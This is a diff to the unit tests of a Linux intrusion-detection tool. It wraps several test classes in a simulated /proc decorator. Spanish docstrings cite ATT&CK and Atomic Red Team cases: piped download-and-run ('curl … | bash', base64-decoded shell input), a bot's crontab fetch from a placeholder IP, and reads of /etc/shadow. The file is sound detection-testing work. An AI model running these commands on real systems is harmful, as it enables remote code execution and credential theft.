@@ -17,6 +17,7 @@ from unittest import mock
 sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "src"))
 
 from arx.modules import attack, execwatch, procring, profile, response  # noqa: E402
+import _fakeproc  # noqa: E402  (pids inventados: su /proc, simulado)
 
 NOW = datetime(2026, 12, 8, 12, 0, tzinfo=timezone.utc)
 
@@ -27,6 +28,7 @@ def ev(argv, exe=None, unit="system.slice/run-u42.service", **kw):
             "parent_exe": "/usr/lib/systemd/systemd", **kw}
 
 
+@_fakeproc.isolated
 class WritableScript(unittest.TestCase):
     def setUp(self):
         p = mock.patch.object(procring, "package_manager", lambda pid: False)
@@ -83,6 +85,7 @@ class WritableScript(unittest.TestCase):
                                                           ppid=7)), "/var/tmp/rpm-tmp.Ab12")
 
 
+@_fakeproc.isolated
 class FreshScript(unittest.TestCase):
     """B101 (ATT&CK, «Linux Download File and Run»): `curl -sO …/atomic.sh; bash atomic.sh` desde un
     servicio, fuera de /tmp, no se veía. Un script recién escrito que ningún paquete instaló se juzga igual."""
@@ -221,6 +224,7 @@ class EvidenceDevices(unittest.TestCase):
         self.assertEqual(kept, [])
 
 
+@_fakeproc.isolated
 class Hot(unittest.TestCase):
     def setUp(self):
         p = mock.patch.object(procring, "package_manager", lambda pid: False)
@@ -257,6 +261,7 @@ if __name__ == "__main__":
     unittest.main()
 
 
+@_fakeproc.isolated
 class OneOffUnitSecrets(unittest.TestCase):
     """Atomic Red Team T1003.008 («Access /etc/shadow»), como un servicio: una unidad de systemd-run no tiene perfil
     (nada aprendido) y su lectura de shadow se descartaba."""
@@ -276,6 +281,7 @@ class OneOffUnitSecrets(unittest.TestCase):
         self.assertIn("systemd-run", got[0]["detail"])
 
 
+@_fakeproc.isolated
 class Piped(unittest.TestCase):
     """Atomic Red Team T1059.004 «Command-Line Interface» (`curl … | bash`) y «Obfuscated command line scripts»
     (`echo … | base64 -d | /bin/bash`): el intérprete lee su entrada; la línea de su padre lo delata."""
@@ -356,6 +362,7 @@ class SetcapFromAService(unittest.TestCase):
             self.assertEqual(profile._caps_findings(), [])
 
 
+@_fakeproc.isolated
 class ReviewPhase7(unittest.TestCase):
     """/code-review de la fase 7."""
 
@@ -433,6 +440,7 @@ class UrgentExec(unittest.TestCase):
         self.assertFalse(execwatch.urgent_exec({"exe": "/usr/bin/sleep", "argv": ["sleep", "5"]}))
 
 
+@_fakeproc.isolated
 class CronPipedDownload(unittest.TestCase):
     """Servidor de pruebas: el bot dejó en el crontab de la cuenta asaltada `curl -s <IP>/.x/black3 | bash`."""
 
